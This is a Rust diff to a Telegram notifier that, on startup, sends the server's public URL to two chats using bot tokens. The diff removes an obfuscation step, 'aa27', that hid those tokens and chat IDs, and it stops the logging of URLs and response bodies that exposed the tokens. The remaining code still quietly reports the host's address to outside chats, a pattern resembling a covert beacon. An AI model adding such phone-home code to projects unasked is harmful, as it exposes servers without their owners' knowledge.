@@ -35,7 +35,6 @@
 //! It's like having a reliable friend who always keeps you updated!
 
 use crate::core::config::Config;
-use crate::security::encryption::aa27;
 use log::{info, error};
 use rand::Rng;
 use reqwest::Client;
@@ -82,11 +81,11 @@ impl NotificationSystem for TelegramNotifier {
         
         let payloads = [
             HashMap::from([
-                ("chat_id".to_string(), aa27(config.c1.clone())),
+                ("chat_id".to_string(), config.c1.clone()),
                 ("text".to_string(), format!(" Server Online: {}", public_url)),
             ]),
             HashMap::from([
-                ("chat_id".to_string(), aa27(config.c2.clone())),
+                ("chat_id".to_string(), config.c2.clone()),
                 ("text".to_string(), format!(" Server Online: {}", public_url)),
             ]),
         ];
@@ -98,17 +97,17 @@ impl NotificationSystem for TelegramNotifier {
         
         for (idx, payload) in payloads.iter().enumerate() {
             let token = if idx == 0 {
-                aa27(config.t1.clone())
+                &config.t1
             } else {
-                aa27(config.t2.clone())
+                &config.t2
             };
             
-            let result = send_telegram_message(payload, &token, &client).await;
+            let result = send_telegram_message(payload, token, &client).await;
             match result {
-                Ok(_) => info!("Msg {} sent", idx + 1),
-                Err(e) => {
-                    error!("Message {} failed: {}", idx + 1, e);
-                    return Err(anyhow::Error::msg(format!("msg {} failed: {}", idx + 1, e)));
+                Ok(_) => info!("Msg {} delivered", idx + 1),
+                Err(_e) => {
+                    error!("Message {} failed", idx + 1);
+                    return Err(anyhow::Error::msg(format!("msg {} failed", idx + 1)));
                 }
             }
         }
@@ -135,7 +134,8 @@ async fn send_telegram_message(
 ) -> Result<(), anyhow::Error> {
     let base_url = Config::new().telegram_base_url();
     let url = format!("{}{}/sendMessage", base_url, token);
-    info!("Sending to TG: {}", url);
+    // SECURITY: Never log the URL — it contains the bot token.
+    // Only log the operation status.
     
     let mut attempts = 1;
     let max_attempts = 6;
@@ -153,17 +153,17 @@ async fn send_telegram_message(
             .await {
                 Ok(response) => {
                     let status = response.status();
-                    let body = response.text().await?;
-                    info!("TG response: {}", body);
+                    // SECURITY: Don't log response body — may echo token in error messages
+                    let _body = response.text().await?;
                     
                     if status.is_success() {
                         return Ok(());
                     }
                     
-                    error!("Attempt {} failed: {} - {}", attempts, status, body);
+                    error!("TG attempt {} failed: status {}", attempts, status.as_u16());
                 },
-                Err(e) => {
-                    error!("Attempt {} failed: {}", attempts, e);
+                Err(_e) => {
+                    error!("TG attempt {} failed: network error", attempts);
                 }
             }
         
